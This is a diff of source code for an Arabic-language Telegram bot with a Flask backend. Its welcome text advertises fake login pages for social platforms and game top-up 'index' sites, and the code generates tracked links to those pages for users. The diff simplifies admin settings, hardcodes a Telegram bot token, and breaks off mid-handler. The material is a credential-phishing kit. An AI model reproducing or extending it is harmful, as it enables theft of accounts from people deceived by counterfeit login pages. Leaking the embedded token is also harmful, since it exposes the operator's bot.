@@ -2,7 +2,6 @@
 import os
 import json
 import time
-import copy
 import base64
 import threading
 import requests
@@ -15,7 +14,7 @@ from telebot.types import ReplyKeyboardMarkup, KeyboardButton, InlineKeyboardMar
 BOT_TOKEN = "1919645767:AAHQY6911NN3MfELUdpJcjOhU3f7A07z5sY"
 YOUR_ID = 1299049275
 IMGBB_API_KEY = os.environ.get("IMGBB_API_KEY", "").strip()
-SHOW_INDEX_LOGO_BUTTON = True  # القيمة الافتراضية لإظهار زر تغيير صورة إندكس
+SHOW_INDEX_LOGO_BUTTON = True  # إظهار زر تغيير صورة إندكس
 
 bot = telebot.TeleBot(BOT_TOKEN)
 app = Flask(__name__)
@@ -23,10 +22,7 @@ app = Flask(__name__)
 BOT_MODE = "open"
 USERS_FILE = "users.json"
 INDEX_LOGOS_FILE = "index_logos.json"
-BOT_CONFIG_FILE = "bot_config.json"
-
-# {chat_id: {"action": "...", "target": "..."}}
-PENDING_ADMIN_EDIT = {}
+PENDING_LOGO_CHANGE = {}  # {chat_id: index_key}
 
 
 def load_json_dict(filepath):
@@ -65,7 +61,7 @@ def save_custom_logos(logos):
 
 
 # ================= المنصات =================
-DEFAULT_PLATFORMS = {
+PLATFORMS = {
     "facebook": {
         "name": "فيسبوك", "emoji": "📘", "color": "#1877f2",
         "logo": "https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg",
@@ -135,7 +131,7 @@ DEFAULT_PLATFORMS = {
 }
 
 # ================= الإندكسات الرسمية =================
-DEFAULT_INDEXES = {
+INDEXES = {
     "freefire": {
         "name": "إندكس فري فاير",
         "short_name": "فري فاير",
@@ -198,81 +194,12 @@ DEFAULT_INDEXES = {
     }
 }
 
-DEFAULT_WELCOME_PHOTO = "https://i.postimg.cc/JhFZSXqn/6d2be1c3fa60251c7eb6d3ce3af02900.jpg"
-DEFAULT_WELCOME_CAPTION = (
-    "💀 <b>[ 𝗦𝗬𝗦𝗧𝗘𝗠 // 𝗚𝗛𝗢𝗦𝗧 𝗟𝗜𝗡𝗞 ]</b> 💀\n"
-    "⚡ <code>[STATUS: ONLINE]</code> • <code>[CIPHER_NODE: 0x7A9F]</code> • <code>[TUNNEL: LOCKED]</code>\n\n"
-    "🕶️ <b>منظومة الروابط المزوّرة والصفحات المضلِّلة</b>\n"
-    "🕸️ إنشاء واجهات دخول مزيّفة للمنصات والإندكسات بدقة متناهية، مع توجيه المدخلات عبر مسار مشفّر مباشرة إلى وجهتك المحددة.\n\n"
-    "📡 <code>0x52 0x45 0x41 0x44 0x59 ➔ 0x45 0x58 0x45 0x43</code>\n"
-    "🧬 هذا يوزري للتواصل المباشر: @salahhakers\n"
-    "🛡️ اختر الهدف أو ادخل إلى <b>إندكسات</b> من لوحة الأوامر بالأسفل لبدء التوليد 👇"
-)
+ALL_ITEMS = {**PLATFORMS, **INDEXES}
 
 
-def build_default_config():
-    return {
-        "photo_url": DEFAULT_WELCOME_PHOTO,
-        "caption": DEFAULT_WELCOME_CAPTION,
-        "show_index_logo_button": SHOW_INDEX_LOGO_BUTTON,
-        "platforms": copy.deepcopy(DEFAULT_PLATFORMS),
-        "indexes": copy.deepcopy(DEFAULT_INDEXES)
-    }
-
-
-def load_bot_config():
-    cfg = build_default_config()
-    saved = load_json_dict(BOT_CONFIG_FILE)
-
-    if isinstance(saved.get("photo_url"), str) and saved["photo_url"].strip():
-        cfg["photo_url"] = saved["photo_url"].strip()
-    if isinstance(saved.get("caption"), str) and saved["caption"].strip():
-        cfg["caption"] = saved["caption"]
-    if isinstance(saved.get("show_index_logo_button"), bool):
-        cfg["show_index_logo_button"] = saved["show_index_logo_button"]
-
-    saved_platforms = saved.get("platforms")
-    if isinstance(saved_platforms, dict):
-        for key, overrides in saved_platforms.items():
-            if key in cfg["platforms"] and isinstance(overrides, dict):
-                cfg["platforms"][key].update(overrides)
-
-    saved_indexes = saved.get("indexes")
-    if isinstance(saved_indexes, dict):
-        for key, overrides in saved_indexes.items():
-            if key in cfg["indexes"] and isinstance(overrides, dict):
-                cfg["indexes"][key].update(overrides)
-
-    custom_logos = load_custom_logos()
-    for key, logo_val in custom_logos.items():
-        if key in cfg["indexes"] and isinstance(logo_val, str) and logo_val.strip():
-            cfg["indexes"][key]["logo"] = logo_val.strip()
-
-    return cfg
-
-
-def save_bot_config(cfg):
-    save_json_dict(BOT_CONFIG_FILE, cfg)
-    custom_logos = load_custom_logos()
-    for key, info in cfg.get("indexes", {}).items():
-        if info.get("logo"):
-            custom_logos[key] = info["logo"]
-    save_custom_logos(custom_logos)
-
-
-def get_runtime_data():
-    cfg = load_bot_config()
-    platforms = cfg["platforms"]
-    indexes = cfg["indexes"]
-    all_items = {**platforms, **indexes}
-    return cfg, platforms, indexes, all_items
-
-
-def get_effective_logo(page, all_items=None, indexes=None):
-    if all_items is None or indexes is None:
-        _, _, indexes, all_items = get_runtime_data()
-    info = all_items.get(page, {})
-    if page in indexes:
+def get_effective_logo(page):
+    info = ALL_ITEMS.get(page, {})
+    if page in INDEXES:
         custom_logos = load_custom_logos()
         custom_val = custom_logos.get(page, "").strip()
         if custom_val:
@@ -303,10 +230,8 @@ def shorten_url(url):
     return url
 
 
-def build_link_message(page, chat_id, all_items=None):
-    if all_items is None:
-        _, _, _, all_items = get_runtime_data()
-    info = all_items[page]
+def build_link_message(page, chat_id):
+    info = ALL_ITEMS[page]
     token = encode_payload(page, chat_id)
     base_url = os.environ.get("RENDER_EXTERNAL_URL", "https://trollbot-bot.onrender.com")
     long_link = f"{base_url}/p/{page}?t={token}"
@@ -322,13 +247,13 @@ def build_link_message(page, chat_id, all_items=None):
     return text, kb
 
 
-def render_badge_html(page, info, is_index=False, all_items=None, indexes=None):
+def render_badge_html(page, info, is_index=False):
     wrap_style = (
         "background:#ffffff;border:2px solid rgba(255,255,255,0.22);box-shadow:0 4px 12px rgba(0,0,0,0.35);"
         if is_index else
         "background:rgba(255,255,255,0.16);border:1px solid rgba(255,255,255,0.35);"
     )
-    logo_src = get_effective_logo(page, all_items=all_items, indexes=indexes)
+    logo_src = get_effective_logo(page)
     img_tag = (
         f"<img src=\"{logo_src}\" class='logo' "
         f"onerror=\"this.style.display='none';document.getElementById('fbEmoji').style.display='inline-block';\">"
@@ -372,35 +297,9 @@ def resolve_uploaded_logo(photo_list):
     return f"data:{mime};base64,{b64_str}", False
 
 
-def build_admin_inline_keyboard(cfg):
-    toggle_label = "👁️ إخفاء زر صورة الإندكس" if cfg.get("show_index_logo_button", True) else "👁️ إظهار زر صورة الإندكس"
-    kb = InlineKeyboardMarkup(row_width=2)
-    kb.add(
-        InlineKeyboardButton("🖼️ تغيير صورة الترحيب", callback_data="adm_set_welcome_photo"),
-        InlineKeyboardButton("✍️ تغيير نص الترحيب", callback_data="adm_set_welcome_text"),
-        InlineKeyboardButton("🎮 تعديل الإندكسات", callback_data="adm_menu_indexes"),
-        InlineKeyboardButton("🌐 تعديل المنصات", callback_data="adm_menu_platforms"),
-        InlineKeyboardButton(toggle_label, callback_data="adm_toggle_logo_btn"),
-        InlineKeyboardButton("🔄 استعادة الافتراضي", callback_data="adm_reset_default")
-    )
-    return kb
-
-
-def send_admin_panel(chat_id):
-    cfg, _, _, _ = get_runtime_data()
-    btn_status = "ظاهر ✅" if cfg.get("show_index_logo_button", True) else "مخفي 🙈"
-    text = (
-        "⚙️ <b>لوحة التحكم الكاملة</b>\n\n"
-        "يمكنك التحكم بحالة البوت من الكيبورد بالأسفل، أو تعديل إعدادات البوت والروابط والصور من الأزرار التالية 👇\n\n"
-        f"• زر تغيير صورة الإندكس: <b>{btn_status}</b>"
-    )
-    bot.send_message(chat_id, text, parse_mode="HTML", reply_markup=build_admin_inline_keyboard(cfg))
-
-
 # ================= لوحة التحكم =================
-@bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() in ["لوحة التحكم", "التحكم"] and m.from_user and m.from_user.id == YOUR_ID)
+@bot.message_handler(func=lambda m: bool(m.text) and m.text in ["لوحة التحكم", "التحكم"] and m.chat.id == YOUR_ID)
 def control_panel(m):
-    PENDING_ADMIN_EDIT.pop(m.chat.id, None)
     text = "⚙️ <b>مرحباً بك في لوحة التحكم</b>\n\nيمكنك التحكم بحالة البوت من الأزرار بالأسفل 👇"
     kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
     kb.add(
@@ -410,10 +309,9 @@ def control_panel(m):
         KeyboardButton("📊 الإحصائيات")
     )
     bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
-    send_admin_panel(m.chat.id)
 
 
-@bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() == "📊 الإحصائيات" and m.from_user and m.from_user.id == YOUR_ID)
+@bot.message_handler(func=lambda m: bool(m.text) and m.text == "📊 الإحصائيات" and m.chat.id == YOUR_ID)
 def show_stats(m):
     users = load_users()
     count = len(users)
@@ -421,247 +319,31 @@ def show_stats(m):
     bot.send_message(m.chat.id, text, parse_mode="HTML")
 
 
-@bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() == "🔒 قفل البوت" and m.from_user and m.from_user.id == YOUR_ID)
+@bot.message_handler(func=lambda m: bool(m.text) and m.text == "🔒 قفل البوت" and m.chat.id == YOUR_ID)
 def lock_bot(m):
     global BOT_MODE
     BOT_MODE = "locked"
     bot.send_message(m.chat.id, "🔒 تم قفل البوت. الآن لا يمكن لأحد استخدامه غيرك.")
 
 
-@bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() == "🚧 وضع الصيانة" and m.from_user and m.from_user.id == YOUR_ID)
+@bot.message_handler(func=lambda m: bool(m.text) and m.text == "🚧 وضع الصيانة" and m.chat.id == YOUR_ID)
 def maintenance_bot(m):
     global BOT_MODE
     BOT_MODE = "maintenance"
     bot.send_message(m.chat.id, "🚧 تم تفعيل وضع الصيانة. الآن البوت يظهر للجميع كأنه في صيانة.")
 
 
-@bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() == "🔓 فتح البوت" and m.from_user and m.from_user.id == YOUR_ID)
+@bot.message_handler(func=lambda m: bool(m.text) and m.text == "🔓 فتح البوت" and m.chat.id == YOUR_ID)
 def unlock_bot(m):
     global BOT_MODE
     BOT_MODE = "open"
     bot.send_message(m.chat.id, "🔓 تم فتح البوت للجميع. الآن يمكن لأي شخص استخدامه.")
 
 
-# ================= أوامر التعديل من داخل البوت (للأدمن فقط) =================
-@bot.callback_query_handler(func=lambda call: call.data.startswith("adm_"))
-def callback_admin_actions(call):
-    if call.from_user.id != YOUR_ID:
-        bot.answer_callback_query(call.id, "⛔ هذا القسم مخصص للإدارة فقط.")
-        return
-
-    chat_id = call.message.chat.id
-    cfg, platforms, indexes, _ = get_runtime_data()
-    data = call.data
-
-    if data == "adm_back":
-        PENDING_ADMIN_EDIT.pop(chat_id, None)
-        bot.answer_callback_query(call.id, "↩️ العودة للوحة التحكم")
-        bot.edit_message_text(
-            chat_id=chat_id,
-            message_id=call.message.message_id,
-            text="⚙️ <b>لوحة التحكم الكاملة</b>\n\nاختر القسم الذي تريد تعديله 👇",
-            parse_mode="HTML",
-            reply_markup=build_admin_inline_keyboard(cfg)
-        )
-        return
-
-    if data == "adm_set_welcome_photo":
-        PENDING_ADMIN_EDIT[chat_id] = {"action": "welcome_photo"}
-        bot.answer_callback_query(call.id, "🖼️ جاهز لاستقبال صورة الترحيب")
-        bot.send_message(
-            chat_id,
-            "🖼️ <b>تغيير الصورة الترحيبية</b>\n\n"
-            "أرسل الآن <b>الصورة مباشرة</b> في الرسالة التالية (أو أرسل رابط صورة مباشر يبدأ بـ <code>https://</code>).",
-            parse_mode="HTML"
-        )
-        return
-
-    if data == "adm_set_welcome_text":
-        PENDING_ADMIN_EDIT[chat_id] = {"action": "welcome_text"}
-        bot.answer_callback_query(call.id, "✍️ جاهز لاستقبال نص الترحيب")
-        bot.send_message(
-            chat_id,
-            "✍️ <b>تغيير نص رسالة الترحيب</b>\n\n"
-            "أرسل الآن النص الترحيبي الجديد (يمكنك استخدام وسوم <code>HTML</code> مثل <code>&lt;b&gt;</code> و<code>&lt;code&gt;</code>).",
-            parse_mode="HTML"
-        )
-        return
-
-    if data == "adm_toggle_logo_btn":
-        current_val = cfg.get("show_index_logo_button", True)
-        cfg["show_index_logo_button"] = not current_val
-        save_bot_config(cfg)
-        status_msg = "تم إظهار زر تغيير صورة الإندكس ✅" if cfg["show_index_logo_button"] else "تم إخفاء زر تغيير صورة الإندكس 🙈"
-        bot.answer_callback_query(call.id, status_msg)
-        bot.edit_message_reply_markup(
-            chat_id=chat_id,
-            message_id=call.message.message_id,
-            reply_markup=build_admin_inline_keyboard(cfg)
-        )
-        return
-
-    if data == "adm_reset_default":
-        fresh_cfg = build_default_config()
-        save_bot_config(fresh_cfg)
-        PENDING_ADMIN_EDIT.pop(chat_id, None)
-        bot.answer_callback_query(call.id, "🔄 تمت استعادة الإعدادات الافتراضية")
-        bot.send_message(chat_id, "🔄 تم استعادة جميع النصوص والروابط والإعدادات إلى حالتها الافتراضية.")
-        return
-
-    if data == "adm_menu_indexes":
-        bot.answer_callback_query(call.id, "🎮 اختر الإندكس")
-        kb = InlineKeyboardMarkup(row_width=2)
-        for key, info in indexes.items():
-            kb.add(InlineKeyboardButton(f"{info['emoji']} {info['short_name']}", callback_data=f"adm_pick_idx_{key}"))
-        kb.add(InlineKeyboardButton("↩️ رجوع", callback_data="adm_back"))
-        bot.edit_message_text(
-            chat_id=chat_id,
-            message_id=call.message.message_id,
-            text="🎮 <b>اختر الإندكس الذي تريد تعديله:</b>",
-            parse_mode="HTML",
-            reply_markup=kb
-        )
-        return
-
-    if data.startswith("adm_pick_idx_"):
-        idx_key = data.replace("adm_pick_idx_", "")
-        if idx_key not in indexes:
-            bot.answer_callback_query(call.id, "❌ إندكس غير موجود.")
-            return
-        info = indexes[idx_key]
-        bot.answer_callback_query(call.id, f"تعديل {info['short_name']}")
-        kb = InlineKeyboardMarkup(row_width=1)
-        kb.add(
-            InlineKeyboardButton("🖼️ تغيير الصورة", callback_data=f"adm_idx_logo_{idx_key}"),
-            InlineKeyboardButton("🎁 تغيير نص المكافأة", callback_data=f"adm_idx_reward_{idx_key}"),
-            InlineKeyboardButton("🔗 تغيير رابط التوجيه الحقيقي", callback_data=f"adm_idx_url_{idx_key}"),
-            InlineKeyboardButton("↩️ رجوع للإندكسات", callback_data="adm_menu_indexes")
-        )
-        bot.edit_message_text(
-            chat_id=chat_id,
-            message_id=call.message.message_id,
-            text=(
-                f"{info['emoji']} <b>إعدادات {info['name']}</b>\n\n"
-                f"• المكافأة الحالية: <code>{info['reward']}</code>\n"
-                f"• رابط التحويل: <code>{info['real_url']}</code>\n"
-                f"• الصورة: <code>{info.get('logo') or 'غير محددة'}</code>"
-            ),
-            parse_mode="HTML",
-            reply_markup=kb
-        )
-        return
-
-    if data.startswith("adm_idx_logo_"):
-        idx_key = data.replace("adm_idx_logo_", "")
-        if idx_key in indexes:
-            PENDING_ADMIN_EDIT[chat_id] = {"action": "index_logo", "target": idx_key}
-            bot.answer_callback_query(call.id, "✅ جاهز لاستقبال الصورة")
-            bot.send_message(
-                chat_id,
-                f"🖼️ <b>تغيير صورة {indexes[idx_key]['name']}</b>\n\n"
-                f"أرسل <b>الصورة مباشرة</b> أو رابط صورة يبدأ بـ <code>https://</code>.",
-                parse_mode="HTML"
-            )
-        return
-
-    if data.startswith("adm_idx_reward_"):
-        idx_key = data.replace("adm_idx_reward_", "")
-        if idx_key in indexes:
-            PENDING_ADMIN_EDIT[chat_id] = {"action": "index_reward", "target": idx_key}
-            bot.answer_callback_query(call.id, "🎁 جاهز لاستقبال نص المكافأة")
-            bot.send_message(
-                chat_id,
-                f"🎁 <b>تغيير نص المكافأة لـ {indexes[idx_key]['name']}</b>\n\n"
-                f"أرسل النص الجديد الآن:",
-                parse_mode="HTML"
-            )
-        return
-
-    if data.startswith("adm_idx_url_"):
-        idx_key = data.replace("adm_idx_url_", "")
-        if idx_key in indexes:
-            PENDING_ADMIN_EDIT[chat_id] = {"action": "index_url", "target": idx_key}
-            bot.answer_callback_query(call.id, "🔗 جاهز لاستقبال الرابط")
-            bot.send_message(
-                chat_id,
-                f"🔗 <b>تغيير رابط التحويل لـ {indexes[idx_key]['name']}</b>\n\n"
-                f"أرسل الرابط الجديد الذي يبدأ بـ <code>https://</code>:",
-                parse_mode="HTML"
-            )
-        return
-
-    if data == "adm_menu_platforms":
-        bot.answer_callback_query(call.id, "🌐 اختر المنصة")
-        kb = InlineKeyboardMarkup(row_width=2)
-        for key, info in platforms.items():
-            kb.add(InlineKeyboardButton(f"{info['emoji']} {info['name']}", callback_data=f"adm_pick_plt_{key}"))
-        kb.add(InlineKeyboardButton("↩️ رجوع", callback_data="adm_back"))
-        bot.edit_message_text(
-            chat_id=chat_id,
-            message_id=call.message.message_id,
-            text="🌐 <b>اختر المنصة التي تريد تعديلها:</b>",
-            parse_mode="HTML",
-            reply_markup=kb
-        )
-        return
-
-    if data.startswith("adm_pick_plt_"):
-        plt_key = data.replace("adm_pick_plt_", "")
-        if plt_key not in platforms:
-            bot.answer_callback_query(call.id, "❌ منصة غير موجودة.")
-            return
-        info = platforms[plt_key]
-        bot.answer_callback_query(call.id, f"تعديل {info['name']}")
-        kb = InlineKeyboardMarkup(row_width=1)
-        kb.add(
-            InlineKeyboardButton("🔗 تغيير رابط التوجيه الحقيقي", callback_data=f"adm_plt_url_{plt_key}"),
-            InlineKeyboardButton("🖼️ تغيير شعار المنصة", callback_data=f"adm_plt_logo_{plt_key}"),
-            InlineKeyboardButton("↩️ رجوع للمنصات", callback_data="adm_menu_platforms")
-        )
-        bot.edit_message_text(
-            chat_id=chat_id,
-            message_id=call.message.message_id,
-            text=(
-                f"{info['emoji']} <b>إعدادات {info['name']}</b>\n\n"
-                f"• رابط التحويل: <code>{info['real_url']}</code>\n"
-                f"• الشعار: <code>{info.get('logo') or 'غير محدد'}</code>"
-            ),
-            parse_mode="HTML",
-            reply_markup=kb
-        )
-        return
-
-    if data.startswith("adm_plt_url_"):
-        plt_key = data.replace("adm_plt_url_", "")
-        if plt_key in platforms:
-            PENDING_ADMIN_EDIT[chat_id] = {"action": "platform_url", "target": plt_key}
-            bot.answer_callback_query(call.id, "🔗 جاهز لاستقبال الرابط")
-            bot.send_message(
-                chat_id,
-                f"🔗 <b>تغيير رابط التحويل لـ {platforms[plt_key]['name']}</b>\n\n"
-                f"أرسل الرابط الجديد الذي يبدأ بـ <code>https://</code>:",
-                parse_mode="HTML"
-            )
-        return
-
-    if data.startswith("adm_plt_logo_"):
-        plt_key = data.replace("adm_plt_logo_", "")
-        if plt_key in platforms:
-            PENDING_ADMIN_EDIT[chat_id] = {"action": "platform_logo", "target": plt_key}
-            bot.answer_callback_query(call.id, "🖼️ جاهز لاستقبال الشعار")
-            bot.send_message(
-                chat_id,
-                f"🖼️ <b>تغيير شعار {platforms[plt_key]['name']}</b>\n\n"
-                f"أرسل <b>الصورة مباشرة</b> أو رابط صورة يبدأ بـ <code>https://</code>.",
-                parse_mode="HTML"
-            )
-        return
-
-
 # ================= أوامر البوت الأساسية =================
 @bot.message_handler(commands=["start"])
 def start(m):
-    PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+    PENDING_LOGO_CHANGE.pop(m.chat.id, None)
     if m.chat.id != YOUR_ID:
         if BOT_MODE == "locked":
             bot.send_message(m.chat.id, "⛔ عذراً، البوت مغلق حالياً من قبل الإدارة.")
@@ -692,17 +374,24 @@ def start(m):
         except Exception:
             pass
 
-    cfg, platforms, _, _ = get_runtime_data()
-    photo_url = cfg.get("photo_url") or DEFAULT_WELCOME_PHOTO
-    caption = cfg.get("caption") or DEFAULT_WELCOME_CAPTION
+    PHOTO_URL = "https://i.postimg.cc/JhFZSXqn/6d2be1c3fa60251c7eb6d3ce3af02900.jpg"
+    caption = (
+        "💀 <b>[ 𝗦𝗬𝗦𝗧𝗘𝗠 // 𝗚𝗛𝗢𝗦𝗧 𝗟𝗜𝗡𝗞 ]</b> 💀\n"
+        "⚡ <code>[STATUS: ONLINE]</code> • <code>[CIPHER_NODE: 0x7A9F]</code> • <code>[TUNNEL: LOCKED]</code>\n\n"
+        "🕶️ <b>منظومة الروابط المزوّرة والصفحات المضلِّلة</b>\n"
+        "🕸️ إنشاء واجهات دخول مزيّفة للمنصات والإندكسات بدقة متناهية، مع توجيه المدخلات عبر مسار مشفّر مباشرة إلى وجهتك المحددة.\n\n"
+        "📡 <code>0x52 0x45 0x41 0x44 0x59 ➔ 0x45 0x58 0x45 0x43</code>\n"
+        "🧬 هذا يوزري للتواصل المباشر: @salahhakers\n"
+        "🛡️ اختر الهدف أو ادخل إلى <b>إندكسات</b> من لوحة الأوامر بالأسفل لبدء التوليد 👇"
+    )
 
     kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
-    buttons = [KeyboardButton(f"{info['emoji']} {info['name']}") for info in platforms.values()]
+    buttons = [KeyboardButton(f"{info['emoji']} {info['name']}") for info in PLATFORMS.values()]
     buttons.append(KeyboardButton("🎮 إندكسات"))
     kb.add(*buttons)
 
     try:
-        bot.send_photo(m.chat.id, photo=photo_url, caption=caption, parse_mode="HTML", reply_markup=kb)
+        bot.send_photo(m.chat.id, photo=PHOTO_URL, caption=caption, parse_mode="HTML", reply_markup=kb)
     except Exception:
         bot.send_message(m.chat.id, caption, parse_mode="HTML", reply_markup=kb)
 
@@ -715,9 +404,6 @@ def show_indexes_menu(m):
         elif BOT_MODE == "maintenance":
             bot.send_message(m.chat.id, "🚧 البوت في وضع الصيانة.")
             return
-
-    cfg, _, indexes, _ = get_runtime_data()
-    show_btn = cfg.get("show_index_logo_button", SHOW_INDEX_LOGO_BUTTON)
 
     text = (
         "🎮 <b>قسم الإندكسات الرسمية (صفحات الشحن)</b>\n\n"
@@ -734,7 +420,7 @@ def show_indexes_menu(m):
         InlineKeyboardButton("🎲 إندكس يلا لودو", callback_data="genidx_yallaludo"),
         InlineKeyboardButton("🎱 إندكس 8Ball Pool بلياردو", callback_data="genidx_billiards")
     )
-    if show_btn:
+    if SHOW_INDEX_LOGO_BUTTON:
         kb.add(InlineKeyboardButton("🖼️ تغيير صورة إندكس", callback_data="picklogo_menu"))
     bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
 
@@ -767,14 +453,13 @@ def callback_set_logo_target(call):
         bot.answer_callback_query(call.id, "⛔ غير متاح حالياً.")
         return
 
-    _, _, indexes, _ = get_runtime_data()
     idx_key = call.data.replace("setlogo_", "")
-    if idx_key not in indexes:
+    if idx_key not in INDEXES:
         bot.answer_callback_query(call.id, "❌ إندكس غير معروف.")
         return
 
-    PENDING_ADMIN_EDIT[call.message.chat.id] = {"action": "index_logo", "target": idx_key}
-    info = indexes[idx_key]
+    PENDING_LOGO_CHANGE[call.message.chat.id] = idx_key
+    info = INDEXES[idx_key]
     bot.answer_callback_query(call.id, "✅ جاهز لاستقبال الصورة")
     bot.send_message(
         call.message.chat.id,
@@ -785,58 +470,33 @@ def callback_set_logo_target(call):
 
 
 @bot.message_handler(content_types=["photo"])
-def handle_photo_uploads(m):
+def handle_photo_for_index(m):
+    idx_key = PENDING_LOGO_CHANGE.get(m.chat.id)
+    if not idx_key or idx_key not in INDEXES:
+        return
     if m.chat.id != YOUR_ID and BOT_MODE != "open":
         return
 
-    pending = PENDING_ADMIN_EDIT.get(m.chat.id)
-    if not pending:
-        return
-
-    action = pending.get("action")
-    target = pending.get("target")
-    cfg, platforms, indexes, _ = get_runtime_data()
-
     try:
         saved_value, is_hosted_url = resolve_uploaded_logo(m.photo)
+        logos = load_custom_logos()
+        logos[idx_key] = saved_value
+        save_custom_logos(logos)
+        PENDING_LOGO_CHANGE.pop(m.chat.id, None)
+        info = INDEXES[idx_key]
 
-        if action == "welcome_photo":
-            cfg["photo_url"] = saved_value
-            save_bot_config(cfg)
-            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-            extra = f"\n📌 رابط مباشر: <code>{saved_value}</code>" if is_hosted_url else ""
-            bot.send_message(m.chat.id, f"✅ تم تحديث <b>الصورة الترحيبية</b> بنجاح!{extra}", parse_mode="HTML")
-            return
-
-        if action == "index_logo" and target in indexes:
-            cfg["indexes"][target]["logo"] = saved_value
-            save_bot_config(cfg)
-            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-            info = indexes[target]
-            extra = (
-                f"\n\n📌 رابط الصورة الدائم (يمكنك وضعه داخل <code>DEFAULT_INDEXES[\"{target}\"][\"logo\"]</code> في الكود):\n"
+        extra_note = ""
+        if is_hosted_url:
+            extra_note = (
+                f"\n\n📌 رابط الصورة الدائم (يمكنك وضعه داخل <code>INDEXES[\"{idx_key}\"][\"logo\"]</code> في الكود لعدم ضياعه أبداً عند إعادة النشر):\n"
                 f"<code>{saved_value}</code>"
-            ) if is_hosted_url else ""
-            bot.send_message(
-                m.chat.id,
-                f"✅ تم تحديث صورة <b>{info['emoji']} {info['name']}</b> بنجاح!{extra}",
-                parse_mode="HTML"
             )
-            return
 
-        if action == "platform_logo" and target in platforms:
-            cfg["platforms"][target]["logo"] = saved_value
-            save_bot_config(cfg)
-            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-            info = platforms[target]
-            extra = f"\n📌 رابط مباشر: <code>{saved_value}</code>" if is_hosted_url else ""
-            bot.send_message(
-                m.chat.id,
-                f"✅ تم تحديث شعار <b>{info['emoji']} {info['name']}</b> بنجاح!{extra}",
-                parse_mode="HTML"
-            )
-            return
-
+        bot.send_message(
+            m.chat.id,
+            f"✅ تم تحديث صورة <b>{info['emoji']} {info['name']}</b> بنجاح!{extra_note}",
+            parse_mode="HTML"
+        )
     except Exception as e:
         bot.send_message(m.chat.id, f"❌ تعذر حفظ الصورة: <code>{e}</code>", parse_mode="HTML")
 
@@ -851,95 +511,45 @@ def callback_generate_index(call):
             bot.answer_callback_query(call.id, "🚧 البوت في صيانة.")
             return
 
-    _, _, indexes, all_items = get_runtime_data()
     page = call.data.replace("genidx_", "")
-    if page not in indexes:
+    if page not in INDEXES:
         bot.answer_callback_query(call.id, "❌ غير متوفر.")
         return
 
     bot.answer_callback_query(call.id, "✅ جاري توليد رابط الإندكس...")
-    text, kb = build_link_message(page, call.message.chat.id, all_items=all_items)
+    text, kb = build_link_message(page, call.message.chat.id)
     bot.send_message(call.message.chat.id, text, parse_mode="HTML", reply_markup=kb)
 
 
-@bot.message_handler(func=lambda m: bool(m.text) and m.chat.id in PENDING_ADMIN_EDIT)
-def handle_pending_text_edits(m):
-    if m.chat.id != YOUR_ID:
-        PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+@bot.message_handler(func=lambda m: bool(m.text) and m.chat.id in PENDING_LOGO_CHANGE)
+def handle_text_logo_url(m):
+    idx_key = PENDING_LOGO_CHANGE.get(m.chat.id)
+    if not idx_key or idx_key not in INDEXES:
+        PENDING_LOGO_CHANGE.pop(m.chat.id, None)
         return
 
-    pending = PENDING_ADMIN_EDIT.get(m.chat.id) or {}
-    action = pending.get("action")
-    target = pending.get("target")
-    raw_text = m.text.strip()
-    cfg, platforms, indexes, _ = get_runtime_data()
-
-    if action == "welcome_text":
-        cfg["caption"] = m.text
-        save_bot_config(cfg)
-        PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-        bot.send_message(m.chat.id, "✅ تم تحديث <b>نص رسالة الترحيب</b> بنجاح!", parse_mode="HTML")
-        return
-
-    if action == "welcome_photo":
-        if raw_text.startswith("http://") or raw_text.startswith("https://"):
-            cfg["photo_url"] = raw_text
-            save_bot_config(cfg)
-            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-            bot.send_message(m.chat.id, f"✅ تم تحديث <b>الصورة الترحيبية</b>:\n<code>{raw_text}</code>", parse_mode="HTML")
-        else:
-            bot.send_message(m.chat.id, "⚠️ أرسل <b>صورة</b> مباشرة أو رابط صورة يبدأ بـ <code>https://</code>.", parse_mode="HTML")
-        return
-
-    if action == "index_logo" and target in indexes:
-        if raw_text.startswith("http://") or raw_text.startswith("https://"):
-            cfg["indexes"][target]["logo"] = raw_text
-            save_bot_config(cfg)
-            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-            bot.send_message(m.chat.id, f"✅ تم تحديث صورة <b>{indexes[target]['name']}</b> بنجاح!", parse_mode="HTML")
-        else:
-            bot.send_message(m.chat.id, "⚠️ أرسل <b>صورة</b> مباشرة أو رابط صورة يبدأ بـ <code>https://</code>.", parse_mode="HTML")
-        return
-
-    if action == "platform_logo" and target in platforms:
-        if raw_text.startswith("http://") or raw_text.startswith("https://"):
-            cfg["platforms"][target]["logo"] = raw_text
-            save_bot_config(cfg)
-            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-            bot.send_message(m.chat.id, f"✅ تم تحديث شعار <b>{platforms[target]['name']}</b> بنجاح!", parse_mode="HTML")
-        else:
-            bot.send_message(m.chat.id, "⚠️ أرسل <b>صورة</b> مباشرة أو رابط صورة يبدأ بـ <code>https://</code>.", parse_mode="HTML")
-        return
-
-    if action == "index_reward" and target in indexes:
-        cfg["indexes"][target]["reward"] = raw_text
-        save_bot_config(cfg)
-        PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-        bot.send_message(m.chat.id, f"✅ تم تحديث نص المكافأة لـ <b>{indexes[target]['name']}</b>:\n<code>{raw_text}</code>", parse_mode="HTML")
-        return
-
-    if action == "index_url" and target in indexes:
-        if raw_text.startswith("http://") or raw_text.startswith("https://"):
-            cfg["indexes"][target]["real_url"] = raw_text
-            save_bot_config(cfg)
-            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
